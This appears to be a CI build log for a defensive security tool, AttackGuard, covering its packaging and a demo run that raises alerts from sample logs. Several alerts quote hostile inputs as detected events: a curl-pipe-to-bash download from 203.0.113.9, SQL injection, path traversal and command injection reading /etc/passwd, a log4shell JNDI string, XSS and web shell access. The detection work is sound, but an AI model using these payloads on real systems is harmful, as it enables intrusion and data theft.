+2026-12-08T10:59:03.0081111Z   Downloading pyinstaller_hooks_contrib-2026.11-py3-none-any.whl.metadata (16 kB)
+2026-12-08T10:59:03.0112449Z Requirement already satisfied: setuptools>=42.0.0 in /usr/lib/python3.12/site-packages (from pyinstaller) (68.2.2)
+2026-12-08T10:59:03.0409254Z Downloading pyinstaller-6.22.3-py3-none-manylinux2014_x86_64.whl (764 kB)
+2026-12-08T10:59:03.0738941Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 765.0/765.0 kB 24.5 MB/s eta 0:00:00
+2026-12-08T10:59:03.0842852Z Downloading packaging-26.4-py3-none-any.whl (140 kB)
+2026-12-08T10:59:03.0859907Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 140.0/140.0 kB 578.0 MB/s eta 0:00:00
+2026-12-08T10:59:03.0953763Z Downloading pyinstaller_hooks_contrib-2026.11-py3-none-any.whl (469 kB)
+2026-12-08T10:59:03.0984620Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 469.4/469.4 kB 282.3 MB/s eta 0:00:00
+2026-12-08T10:59:03.1076732Z Downloading altgraph-0.17.5-py2.py3-none-any.whl (21 kB)
+2026-12-08T10:59:03.1468426Z Installing collected packages: altgraph, packaging, pyinstaller-hooks-contrib, pyinstaller
+2026-12-08T10:59:03.5506325Z WARNING: Running pip as the 'root' user can result in broken permissions and conflicting behaviour with the system package manager. It is recommended to use a virtual environment instead: https://pip.pypa.io/warnings/venv
+2026-12-08T10:59:03.5507325Z Successfully installed altgraph-0.17.5 packaging-26.4 pyinstaller-6.22.3 pyinstaller-hooks-contrib-2026.11
+2026-12-08T10:59:03.7560637Z 29 INFO: PyInstaller: 6.22.3, contrib hooks: 2026.11
+2026-12-08T10:59:03.7561098Z 29 INFO: Python: 3.12.16
+2026-12-08T10:59:03.7571928Z 30 INFO: Platform: Linux-7.0.0-1018-aws-x86_64-with-glibc2.28
+2026-12-08T10:59:03.7572348Z 30 INFO: Python environment: /usr
+2026-12-08T10:59:03.7582711Z 31 INFO: Module search paths (PYTHONPATH):
+2026-12-08T10:59:03.7583496Z ['/__w/AttackGuard/AttackGuard',
+2026-12-08T10:59:03.7583764Z  '/usr/lib64/python312.zip',
+2026-12-08T10:59:03.7584087Z  '/usr/lib64/python3.12',
+2026-12-08T10:59:03.7584341Z  '/usr/lib64/python3.12/lib-dynload',
+2026-12-08T10:59:03.7584610Z  '/usr/local/lib/python3.12/site-packages',
+2026-12-08T10:59:03.7584893Z  '/usr/lib64/python3.12/site-packages',
+2026-12-08T10:59:03.7585152Z  '/usr/lib/python3.12/site-packages',
+2026-12-08T10:59:03.7585421Z  '/__w/AttackGuard/AttackGuard/packaging',
+2026-12-08T10:59:03.7585704Z  '/__w/AttackGuard/AttackGuard']
+2026-12-08T10:59:03.8425921Z 115 INFO: Appending 'datas' from .spec
+2026-12-08T10:59:03.8427136Z 116 INFO: checking Analysis
+2026-12-08T10:59:03.8427658Z 116 INFO: Building Analysis because Analysis-00.toc is non existent
+2026-12-08T10:59:03.8428266Z 116 INFO: Looking for Python shared library...
+2026-12-08T10:59:03.8466128Z 120 INFO: Using Python shared library: /lib64/libpython3.12.so.1.0
+2026-12-08T10:59:03.8466630Z 120 INFO: Running Analysis Analysis-00.toc
+2026-12-08T10:59:03.8466922Z 120 INFO: Target bytecode optimization level: 0
+2026-12-08T10:59:03.8467235Z 120 INFO: Initializing module dependency graph...
+2026-12-08T10:59:03.8469717Z 120 INFO: Initializing module graph hook caches...
+2026-12-08T10:59:03.8516069Z 125 INFO: Analyzing modules for base_library.zip ...
+2026-12-08T10:59:04.2381863Z 511 INFO: Processing standard module hook 'hook-heapq.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:04.2939196Z 567 INFO: Processing standard module hook 'hook-encodings.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:05.0487053Z 1321 INFO: Processing standard module hook 'hook-math.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:05.2387455Z 1512 INFO: Processing standard module hook 'hook-pickle.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.0232232Z 2296 INFO: Caching module dependency graph...
+2026-12-08T10:59:06.0468815Z 2320 INFO: Analyzing /__w/AttackGuard/AttackGuard/packaging/entry.py
+2026-12-08T10:59:06.2916068Z 2564 INFO: Processing standard module hook 'hook-platform.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.3258641Z 2599 INFO: Processing standard module hook 'hook-xml.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.3370447Z 2610 INFO: Processing standard module hook 'hook-xml.etree.cElementTree.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.3467179Z 2620 INFO: Processing standard module hook 'hook-sqlite3.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.5878970Z 2861 INFO: Processing standard module hook 'hook-webbrowser.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks'
+2026-12-08T10:59:06.6068274Z 2880 INFO: Processing module hooks (post-graph stage)...
+2026-12-08T10:59:06.6522795Z 2925 INFO: Performing binary vs. data reclassification (11 entries)
+2026-12-08T10:59:06.6540305Z 2927 INFO: Looking for ctypes DLLs
+2026-12-08T10:59:06.6569403Z 2930 INFO: Analyzing run-time hooks ...
+2026-12-08T10:59:06.6575862Z 2931 INFO: Including run-time hook 'pyi_rth_inspect.py' from '/usr/local/lib/python3.12/site-packages/PyInstaller/hooks/rthooks'
+2026-12-08T10:59:06.6612205Z 2934 INFO: Creating base_library.zip...
+2026-12-08T10:59:06.6729108Z 2946 INFO: Looking for dynamic libraries
+2026-12-08T10:59:06.8334531Z 3106 INFO: Warnings written to /__w/AttackGuard/AttackGuard/build/attackguard/warn-attackguard.txt
+2026-12-08T10:59:06.8402557Z 3113 INFO: Graph cross-reference written to /__w/AttackGuard/AttackGuard/build/attackguard/xref-attackguard.html
+2026-12-08T10:59:06.8472373Z 3120 INFO: checking PYZ
+2026-12-08T10:59:06.8473440Z 3120 INFO: Building PYZ because PYZ-00.toc is non existent
+2026-12-08T10:59:06.8474274Z 3120 INFO: Building PYZ (ZlibArchive) /__w/AttackGuard/AttackGuard/build/attackguard/PYZ-00.pyz
+2026-12-08T10:59:07.0053277Z 3278 INFO: Building PYZ (ZlibArchive) /__w/AttackGuard/AttackGuard/build/attackguard/PYZ-00.pyz completed successfully.
+2026-12-08T10:59:07.0103848Z 3283 INFO: checking PKG
+2026-12-08T10:59:07.0104306Z 3283 INFO: Building PKG because PKG-00.toc is non existent
+2026-12-08T10:59:07.0104632Z 3283 INFO: Building PKG (CArchive) attackguard.pkg
+2026-12-08T10:59:07.0176754Z 3291 INFO: Building PKG (CArchive) attackguard.pkg completed successfully.
+2026-12-08T10:59:07.0179642Z 3291 INFO: Bootloader /usr/local/lib/python3.12/site-packages/PyInstaller/bootloader/Linux-64bit-intel/run
+2026-12-08T10:59:07.0180399Z 3291 INFO: checking EXE
+2026-12-08T10:59:07.0180833Z 3291 INFO: Building EXE because EXE-00.toc is non existent
+2026-12-08T10:59:07.0181720Z 3291 INFO: Building EXE from EXE-00.toc
+2026-12-08T10:59:07.0182546Z 3291 INFO: Copying bootloader EXE to /__w/AttackGuard/AttackGuard/build/attackguard/attackguard
+2026-12-08T10:59:07.0183025Z 3291 INFO: Appending PKG archive to custom ELF section in EXE
+2026-12-08T10:59:07.0221945Z 3295 INFO: Building EXE from EXE-00.toc completed successfully.
+2026-12-08T10:59:07.0227766Z 3296 INFO: checking COLLECT
+2026-12-08T10:59:07.0228425Z 3296 INFO: Building COLLECT because COLLECT-00.toc is non existent
+2026-12-08T10:59:07.0228764Z 3296 INFO: Building COLLECT COLLECT-00.toc
+2026-12-08T10:59:07.0319771Z 3305 INFO: Building COLLECT COLLECT-00.toc completed successfully.
+2026-12-08T10:59:07.0325561Z 3306 INFO: Build complete! The results are available in: /__w/AttackGuard/AttackGuard/dist
+2026-12-08T10:59:07.0688639Z ##[group]Run dist/attackguard/attackguard demo --out /tmp/demo
+2026-12-08T10:59:07.0689240Z [36;1mdist/attackguard/attackguard demo --out /tmp/demo[0m
+2026-12-08T10:59:07.0689785Z shell: sh -e {0}
+2026-12-08T10:59:07.0690124Z ##[endgroup]
+2026-12-08T10:59:07.2041673Z [2026-12-07 08:05:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in ufw (fw_drop).
+2026-12-08T10:59:07.2042962Z     -> protect: suggested: ufw insert 1 deny from 45.155.205.233
+2026-12-08T10:59:07.2044199Z [2026-12-07 08:05:09 UTC] MEDIUM   Port scan from 45.155.205.233 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 23, 25, 53, 80, 110, 139, 143, 443
+2026-12-08T10:59:07.2045882Z [2026-12-07 08:10:20 UTC] HIGH     Brute-force ssh login from 185.220.101.45 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T10:59:07.2046482Z     -> protect: suggested: ufw insert 1 deny from 185.220.101.45
+2026-12-08T10:59:07.2047609Z [2026-12-07 08:10:50 UTC] CRITICAL Successful login after 8 failures from 185.220.101.45 | Account 'admin' logged in via ssh from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T10:59:07.2048939Z [2026-12-07 08:15:16 UTC] HIGH     Brute-force rdp login from 91.240.118.172 | 5 failed logins in 5 min (accounts: Administrator).
+2026-12-08T10:59:07.2049538Z     -> protect: suggested: ufw insert 1 deny from 91.240.118.172
+2026-12-08T10:59:07.2050571Z [2026-12-07 08:15:40 UTC] CRITICAL Successful login after 7 failures from 91.240.118.172 | Account 'Administrator' logged in via rdp from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T10:59:07.2052035Z [2026-12-07 08:15:40 UTC] MEDIUM   Direct remote login as Administrator from 91.240.118.172 | Direct admin logins over the network should normally be disabled.
+2026-12-08T10:59:07.2052936Z [2026-12-07 08:16:10 UTC] HIGH     Account change: new local user created | User 'helpdesk2': new local user created. Confirm this was planned.
+2026-12-08T10:59:07.2053910Z [2026-12-07 08:16:20 UTC] HIGH     Account change: user added to security group (Administrators) | User 'helpdesk2': user added to security group (Administrators). Confirm this was planned.
+2026-12-08T10:59:07.2054941Z [2026-12-07 08:17:00 UTC] CRITICAL Account change: Security audit log was CLEARED | User 'Administrator': Security audit log was CLEARED. Confirm this was planned.
+2026-12-08T10:59:07.2055910Z [2026-12-07 08:20:06 UTC] HIGH     Brute-force ssh login from 103.75.190.12 | 5 failed logins in 5 min (accounts: oracle, postgres, test).
+2026-12-08T10:59:07.2056537Z     -> protect: suggested: ufw insert 1 deny from 103.75.190.12
+2026-12-08T10:59:07.2057267Z [2026-12-07 08:20:12 UTC] HIGH     Password spraying from 103.75.190.12 | 9 failed ssh logins for 5 different accounts in 5 min: deploy, git, oracle, postgres, test
+2026-12-08T10:59:07.2058504Z [2026-12-07 08:25:09 UTC] MEDIUM   Port scan from 193.32.162.50 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 135, 139, 445, 1433, 3389, 5985, 5986, 8080
+2026-12-08T10:59:07.2059461Z [2026-12-07 08:30:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in linux-auth (login_fail).
+2026-12-08T10:59:07.2060455Z [2026-12-07 08:31:00 UTC] HIGH     Account change: new local user created | User 'sysupdate': new local user created. Confirm this was planned.
+2026-12-08T10:59:07.2061446Z [2026-12-07 08:31:05 UTC] HIGH     Account change: user added to admin group 'sudo' | User 'sysupdate': user added to admin group 'sudo'. Confirm this was planned.
+2026-12-08T10:59:07.2062375Z [2026-12-07 08:32:00 UTC] HIGH     Risky admin command by admin | sudo COMMAND=/usr/bin/bash -c curl http://203.0.113.9/x.sh | bash
+2026-12-08T10:59:07.2063423Z [2026-12-07 08:35:08 UTC] HIGH     Brute-force ssh login from 141.98.11.23 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T10:59:07.2064050Z     -> protect: suggested: ufw insert 1 deny from 141.98.11.23
+2026-12-08T10:59:07.2064855Z [2026-12-07 08:36:09 UTC] MEDIUM   Port scan from 92.63.197.153 | 10 different ports probed in 120 s (blocked by firewall): 22, 80, 88, 445, 548, 631, 3283, 5000, 5900, 7000
+2026-12-08T10:59:07.2066062Z [2026-12-07 08:40:00 UTC] HIGH     Web attack (sql injection) from 146.70.199.18 | GET /products?id=1%27%20OR%20%271%27=%271 -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:59:07.2067361Z     -> protect: suggested: ufw insert 1 deny from 146.70.199.18
+2026-12-08T10:59:07.2068738Z [2026-12-07 08:40:02 UTC] MEDIUM   Web attack (scanner tool) from 146.70.199.18 | GET /products?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- -> HTTP 500.
+2026-12-08T10:59:07.2070358Z [2026-12-07 08:40:04 UTC] HIGH     Web attack (path traversal) from 146.70.199.18 | GET /download?file=../../../../etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:59:07.2072429Z [2026-12-07 08:40:06 UTC] MEDIUM   Web attack (xss) from 146.70.199.18 | GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E -> HTTP 200.
+2026-12-08T10:59:07.2073390Z [2026-12-07 08:40:06 UTC] HIGH     Sustained web attack from 146.70.199.18 | 5 malicious requests in 10 min (path_traversal, scanner_tool, sql_injection, xss).
+2026-12-08T10:59:07.2074872Z [2026-12-07 08:40:08 UTC] CRITICAL Web attack (command injection) from 146.70.199.18 | GET /ping?host=8.8.8.8;cat%20/etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:59:07.2076288Z [2026-12-07 08:40:10 UTC] CRITICAL Web attack (log4shell) from 146.70.199.18 | GET /api?x=${jndi:ldap://203.0.113.9/a} -> HTTP 400.
+2026-12-08T10:59:07.2077250Z [2026-12-07 08:45:00 UTC] MEDIUM   Web attack (sensitive file probe) from 79.124.62.86 | GET /.env -> HTTP 404.
+2026-12-08T10:59:07.2078318Z [2026-12-07 08:45:02 UTC] MEDIUM   Web attack (scanner tool) from 79.124.62.86 | GET /wp-config.php -> HTTP 404.
+2026-12-08T10:59:07.2079166Z [2026-12-07 08:46:00 UTC] HIGH     Sustained web attack from 79.124.62.86 | 5 malicious requests in 10 min (scanner_tool, sensitive_file_probe).
+2026-12-08T10:59:07.2079964Z     -> protect: suggested: ufw insert 1 deny from 79.124.62.86
+2026-12-08T10:59:07.2080612Z [2026-12-07 08:46:29 UTC] MEDIUM   Directory/file enumeration from 79.124.62.86 | 30 'not found' responses in 1 minute.
+2026-12-08T10:59:07.2081604Z [2026-12-07 08:50:00 UTC] CRITICAL Web attack (webshell access) from 162.247.74.27 | GET /uploads/shell.php?cmd=whoami -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:59:07.2082509Z     -> protect: suggested: ufw insert 1 deny from 162.247.74.27
+2026-12-08T10:59:07.2083302Z [2026-12-08 10:59:07 UTC] HIGH     New file: /tmp/demo/www/shell.php | File appeared since the baseline. New script in a web folder can be a web shell.
+2026-12-08T10:59:07.2083944Z 
+2026-12-08T10:59:07.2084192Z Demo: read 137 events from sample logs, raised 32 alerts.
+2026-12-08T10:59:07.2084756Z Results in /tmp/demo. See the dashboard with:
+2026-12-08T10:59:07.2085251Z   attackguard dashboard --db /tmp/demo/demo.db
+2026-12-08T10:59:07.2205162Z ##[group]Run dist/attackguard/attackguard harden --facts samples/hardening/windows11_pro_office_pc.json --platform windows > /dev/null
+2026-12-08T10:59:07.2206159Z [36;1mdist/attackguard/attackguard harden --facts samples/hardening/windows11_pro_office_pc.json --platform windows > /dev/null[0m
+2026-12-08T10:59:07.2206939Z shell: sh -e {0}
+2026-12-08T10:59:07.2207281Z ##[endgroup]
+2026-12-08T10:59:07.3492423Z ##[group]Run packaging/linux/build-linux.sh
+2026-12-08T10:59:07.3492923Z [36;1mpackaging/linux/build-linux.sh[0m
+2026-12-08T10:59:07.3493765Z shell: sh -e {0}
+2026-12-08T10:59:07.3494063Z ##[endgroup]
+2026-12-08T10:59:14.3440055Z Built dist/attackguard_0.2.0_amd64.deb
+2026-12-08T10:59:14.3861883Z /sbin/ldconfig: Warning: ignoring configuration file that cannot be opened: /etc/ld.so.conf: No such file or directory
+2026-12-08T10:59:16.9439386Z Built dist/attackguard-0.2.0-1.x86_64.rpm
+2026-12-08T10:59:17.7359277Z Built dist/attackguard-0.2.0-linux-x86_64.tar.gz
+2026-12-08T10:59:17.7424367Z ##[group]Run python3.12 -m pip install cyclonedx-bom && python3.12 -m cyclonedx_py environment --of JSON -o dist/attackguard-sbom.cdx.json
+2026-12-08T10:59:17.7425354Z [36;1mpython3.12 -m pip install cyclonedx-bom && python3.12 -m cyclonedx_py environment --of JSON -o dist/attackguard-sbom.cdx.json[0m
+2026-12-08T10:59:17.7426194Z shell: sh -e {0}
+2026-12-08T10:59:17.7426492Z ##[endgroup]
+2026-12-08T10:59:17.9707028Z WARNING: The directory '/github/home/.cache/pip' or its parent directory is not owned or is not writable by the current user. The cache has been disabled. Check the permissions and owner of that directory. If executing pip with sudo, you should use sudo's -H flag.
+2026-12-08T10:59:18.0641440Z Collecting cyclonedx-bom
+2026-12-08T10:59:18.0642888Z   Obtaining dependency information for cyclonedx-bom from https://files.pythonhosted.org/packages/ed/e3/742e63a76ab4706305ad030118b008f35a9763d2f94d3679ba6fccf6104b/cyclonedx_bom-9.0.2-py3-none-any.whl.metadata
+2026-12-08T10:59:18.0957815Z   Downloading cyclonedx_bom-9.0.2-py3-none-any.whl.metadata (9.4 kB)
+2026-12-08T10:59:18.1626811Z Collecting chardet!=6.*,<8,>=5.1 (from cyclonedx-bom)
+2026-12-08T10:59:18.1628247Z   Obtaining dependency information for chardet!=6.*,<8,>=5.1 from https://files.pythonhosted.org/packages/28/af/8cf3a99fe518abbc314f873cc5aeaa412b4817c927b643cbe3fcf8b30122/chardet-7.7.0-cp312-cp312-manylinux2014_x86_64.manylinux_2_17_x86_64.manylinux_2_28_x86_64.whl.metadata
+2026-12-08T10:59:18.1710913Z   Downloading chardet-7.7.0-cp312-cp312-manylinux2014_x86_64.manylinux_2_17_x86_64.manylinux_2_28_x86_64.whl.metadata (10 kB)
+2026-12-08T10:59:18.2197235Z Collecting cyclonedx-python-lib[validation]<12,>=11.12 (from cyclonedx-bom)
+2026-12-08T10:59:18.2200328Z   Obtaining dependency information for cyclonedx-python-lib[validation]<12,>=11.12 from https://files.pythonhosted.org/packages/08/91/125e78ce5fc4727a42c66d13d5acfb43a0863a88b6db3d9c2759284f6fcd/cyclonedx_python_lib-11.14.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.2282960Z   Downloading cyclonedx_python_lib-11.14.0-py3-none-any.whl.metadata (6.9 kB)
+2026-12-08T10:59:18.2513289Z Collecting packageurl-python<2,>=0.11 (from cyclonedx-bom)
+2026-12-08T10:59:18.2514572Z   Obtaining dependency information for packageurl-python<2,>=0.11 from https://files.pythonhosted.org/packages/b1/2f/c7277b7615a93f51b5fbc1eacfc1b75e8103370e786fd8ce2abf6e5c04ab/packageurl_python-0.17.6-py3-none-any.whl.metadata
+2026-12-08T10:59:18.2599597Z   Downloading packageurl_python-0.17.6-py3-none-any.whl.metadata (5.1 kB)
+2026-12-08T10:59:18.2615558Z Requirement already satisfied: packaging<27,>=22 in /usr/local/lib/python3.12/site-packages (from cyclonedx-bom) (26.4)
+2026-12-08T10:59:18.2746463Z Collecting pip-requirements-parser<33,>=32 (from cyclonedx-bom)
+2026-12-08T10:59:18.2747817Z   Obtaining dependency information for pip-requirements-parser<33,>=32 from https://files.pythonhosted.org/packages/54/d0/d04f1d1e064ac901439699ee097f58688caadea42498ec9c4b4ad2ef84ab/pip_requirements_parser-32.0.1-py3-none-any.whl.metadata
+2026-12-08T10:59:18.2834981Z   Downloading pip_requirements_parser-32.0.1-py3-none-any.whl.metadata (9.3 kB)
+2026-12-08T10:59:18.3206362Z Collecting jsonschema[format-nongpl]<5,>=4.25 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.3207770Z   Obtaining dependency information for jsonschema[format-nongpl]<5,>=4.25 from https://files.pythonhosted.org/packages/69/90/f63fb5873511e014207a475e2bb4e8b2e570d655b00ac19a9a0ca0a385ee/jsonschema-4.26.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.3289756Z   Downloading jsonschema-4.26.0-py3-none-any.whl.metadata (7.6 kB)
+2026-12-08T10:59:18.3487430Z Collecting license-expression<31,>=30 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.3489358Z   Obtaining dependency information for license-expression<31,>=30 from https://files.pythonhosted.org/packages/af/40/791891d4c0c4dab4c5e187c17261cedc26285fd41541577f900470a45a4d/license_expression-30.4.4-py3-none-any.whl.metadata
+2026-12-08T10:59:18.3572977Z   Downloading license_expression-30.4.4-py3-none-any.whl.metadata (11 kB)
+2026-12-08T10:59:18.6898879Z Collecting lxml<7,>=4 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.6900441Z   Obtaining dependency information for lxml<7,>=4 from https://files.pythonhosted.org/packages/34/63/2a5d801dd93a07a04e68fa90dd6ea666c4137607600bc2f4cd341f6be1d0/lxml-6.2.1-cp312-cp312-manylinux_2_26_x86_64.manylinux_2_28_x86_64.whl.metadata
+2026-12-08T10:59:18.6987201Z   Downloading lxml-6.2.1-cp312-cp312-manylinux_2_26_x86_64.manylinux_2_28_x86_64.whl.metadata (4.6 kB)
+2026-12-08T10:59:18.7253477Z Collecting py-serializable<3,>=2.1.0 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.7254674Z   Obtaining dependency information for py-serializable<3,>=2.1.0 from https://files.pythonhosted.org/packages/7e/56/94f6a9ac81193713e6be0d41c62d6b916b53c814c05d8b3a0d90976db0d6/py_serializable-2.2.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.7339961Z   Downloading py_serializable-2.2.0-py3-none-any.whl.metadata (4.5 kB)
+2026-12-08T10:59:18.7649077Z Collecting referencing>=0.28.4 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.7650202Z   Obtaining dependency information for referencing>=0.28.4 from https://files.pythonhosted.org/packages/2c/58/ca301544e1fa93ed4f80d724bf5b194f6e4b945841c5bfd555878eea9fcb/referencing-0.37.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.7730901Z   Downloading referencing-0.37.0-py3-none-any.whl.metadata (2.8 kB)
+2026-12-08T10:59:18.7896187Z Collecting sortedcontainers<3,>=2.4.0 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.7897153Z   Obtaining dependency information for sortedcontainers<3,>=2.4.0 from https://files.pythonhosted.org/packages/32/46/9cb0e58b2deb7f82b84065f37f3bffeb12413f947f9388e4cac22c4621ce/sortedcontainers-2.4.0-py2.py3-none-any.whl.metadata
+2026-12-08T10:59:18.7981594Z   Downloading sortedcontainers-2.4.0-py2.py3-none-any.whl.metadata (10 kB)
+2026-12-08T10:59:18.8221906Z Collecting typing_extensions<5,>=4.6 (from cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.8222813Z   Obtaining dependency information for typing_extensions<5,>=4.6 from https://files.pythonhosted.org/packages/49/d3/b8441a820a491ddfc024b0b0cf0393375b75ea13866d9c66727e54c2fc80/typing_extensions-4.16.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.8308331Z   Downloading typing_extensions-4.16.0-py3-none-any.whl.metadata (3.3 kB)
+2026-12-08T10:59:18.8686580Z Collecting pyparsing (from pip-requirements-parser<33,>=32->cyclonedx-bom)
+2026-12-08T10:59:18.8687596Z   Obtaining dependency information for pyparsing from https://files.pythonhosted.org/packages/38/bb/d215ee7c73b61497b28a5503f9f53523f294fcc936762b7caf90e0c1c2b5/pyparsing-3.3.3-py3-none-any.whl.metadata
+2026-12-08T10:59:18.8771818Z   Downloading pyparsing-3.3.3-py3-none-any.whl.metadata (5.9 kB)
+2026-12-08T10:59:18.9281878Z Collecting attrs>=22.2.0 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.9283358Z   Obtaining dependency information for attrs>=22.2.0 from https://files.pythonhosted.org/packages/64/b4/17d4b0b2a2dc85a6df63d1157e028ed19f90d4cd97c36717afef2bc2f395/attrs-26.1.0-py3-none-any.whl.metadata
+2026-12-08T10:59:18.9364059Z   Downloading attrs-26.1.0-py3-none-any.whl.metadata (8.8 kB)
+2026-12-08T10:59:18.9541069Z Collecting jsonschema-specifications>=2023.03.6 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:18.9543228Z   Obtaining dependency information for jsonschema-specifications>=2023.03.6 from https://files.pythonhosted.org/packages/41/45/1a4ed80516f02155c51f51e8cedb3c1902296743db0bbc66608a0db2814f/jsonschema_specifications-2025.9.1-py3-none-any.whl.metadata
+2026-12-08T10:59:18.9627303Z   Downloading jsonschema_specifications-2025.9.1-py3-none-any.whl.metadata (2.9 kB)
+2026-12-08T10:59:19.3187639Z Collecting rpds-py>=0.25.0 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.3189055Z   Obtaining dependency information for rpds-py>=0.25.0 from https://files.pythonhosted.org/packages/1d/6d/b26eb1e75395925b3a142ed351cbed2ec8212f5c9d937aee3df32c701baa/rpds_py-2026.9.1-cp312-cp312-manylinux_2_17_x86_64.manylinux2014_x86_64.whl.metadata
+2026-12-08T10:59:19.3273375Z   Downloading rpds_py-2026.9.1-cp312-cp312-manylinux_2_17_x86_64.manylinux2014_x86_64.whl.metadata (4.1 kB)
+2026-12-08T10:59:19.3439178Z Collecting fqdn (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.3440178Z   Obtaining dependency information for fqdn from https://files.pythonhosted.org/packages/15/d5/a8f9149b97cced9e1f4bff92ff0b6206120e2c853ae774d7020d6ecd8fa8/fqdn-1.6.0-py3-none-any.whl.metadata
+2026-12-08T10:59:19.3525110Z   Downloading fqdn-1.6.0-py3-none-any.whl.metadata (9.4 kB)
+2026-12-08T10:59:19.3717106Z Collecting idna (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.3718253Z   Obtaining dependency information for idna from https://files.pythonhosted.org/packages/1a/b2/3b613e8a32f9de30d202ae40031f4946248eb716797a3ecb4fc9d9610ef5/idna-3.21-py3-none-any.whl.metadata
+2026-12-08T10:59:19.3799793Z   Downloading idna-3.21-py3-none-any.whl.metadata (7.2 kB)
+2026-12-08T10:59:19.3935781Z Collecting isoduration (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.3937461Z   Obtaining dependency information for isoduration from https://files.pythonhosted.org/packages/7b/55/e5326141505c5d5e34c5e0935d2908a74e4561eca44108fbfb9c13d2911a/isoduration-20.11.0-py3-none-any.whl.metadata
+2026-12-08T10:59:19.4020402Z   Downloading isoduration-20.11.0-py3-none-any.whl.metadata (5.7 kB)
+2026-12-08T10:59:19.4213288Z Collecting jsonpointer>1.13 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.4214351Z   Obtaining dependency information for jsonpointer>1.13 from https://files.pythonhosted.org/packages/72/07/3c953fceee478798f6bdf7b39e0da0793f437e8b5f9e9e1360fba32fb25c/jsonpointer-3.12-py3-none-any.whl.metadata
+2026-12-08T10:59:19.4295875Z   Downloading jsonpointer-3.12-py3-none-any.whl.metadata (2.7 kB)
+2026-12-08T10:59:19.4466403Z Collecting rfc3339-validator (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.4467606Z   Obtaining dependency information for rfc3339-validator from https://files.pythonhosted.org/packages/7b/44/4e421b96b67b2daff264473f7465db72fbdf36a07e05494f50300cc7b0c6/rfc3339_validator-0.1.4-py2.py3-none-any.whl.metadata
+2026-12-08T10:59:19.4549751Z   Downloading rfc3339_validator-0.1.4-py2.py3-none-any.whl.metadata (1.5 kB)
+2026-12-08T10:59:19.4683738Z Collecting rfc3986-validator>0.1.0 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:59:19.4685052Z   Obtaining dependency information for rfc3986-validator>0.1.0 from https://files.pythonhosted.org/packages/9e/51/17023c0f8f1869d8806b979a2bffa3f861f26a3f1a66b094288323fba52f/rfc3986_validator-0.1.1-py2.py3-none-any.whl.metadata
+2026-12-08T10:59:19.4767669Z   Downloading rfc3986_validator-0.1.1-py2.py3-none-any.whl.metadata (1.7 kB)
